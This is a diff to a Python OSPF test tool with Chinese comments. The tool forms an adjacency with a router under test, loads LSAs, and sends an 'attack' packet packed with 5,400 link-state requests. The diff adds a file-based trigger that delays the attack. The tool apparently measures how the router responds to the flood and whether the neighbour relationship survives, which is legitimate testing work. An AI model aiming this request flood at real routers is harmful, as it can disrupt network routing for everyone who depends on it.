@@ -11,6 +11,8 @@
 怎么走到能发请求的状态:hello 里列出被测 → 我们的路由器号更大,当主,交换数据库描述(我们报空库)→ 被测没有要向我们要的,
 直接到 Full。所以 --rid 必须大于被测的。区域 0,不认证,hello、dead 要与被测配置一致;被测的接口要写 type ptp。
 
+--count 0 只灌库不攻击,配 --hold 维持邻居用。
+
 标准输出一行一个 JSON:
   {"at": "full" | "loaded" | "attack" | "done", "t": 单调时刻, …}
   done 里有:收到的更新报文个数与字节数、--hold 秒里被测是否还在发 hello 并且还认我们
@@ -19,6 +21,7 @@
 import argparse
 import fcntl
 import json
+import os
 import select
 import socket
 import struct
@@ -35,6 +38,7 @@ p.add_argument("--hello", type=int, default=10)
 p.add_argument("--dead", type=int, default=40)
 p.add_argument("--count", type=int, default=32)
 p.add_argument("--lsas", type=int, default=300)
+p.add_argument("--go", help="放好 LSA 之后先等这个文件出现再攻击,等的时候照常维持邻居")
 p.add_argument("--hold", type=float, default=30, help="攻击之后再维持多少秒")
 A = p.parse_args()
 
@@ -185,6 +189,8 @@ if A.mode == "old":
 else:
     one = [struct.pack("!III", 1, rt, rt) for rt in rts]
     attack = packet(3, b"".join((one * (5400 // len(one) + 1))[:5400]))
+while A.go and not os.path.exists(A.go):
+    turn(0.01)
 turn(0)
 got.update(packets=0, bytes=0)
 t0 = time.monotonic()
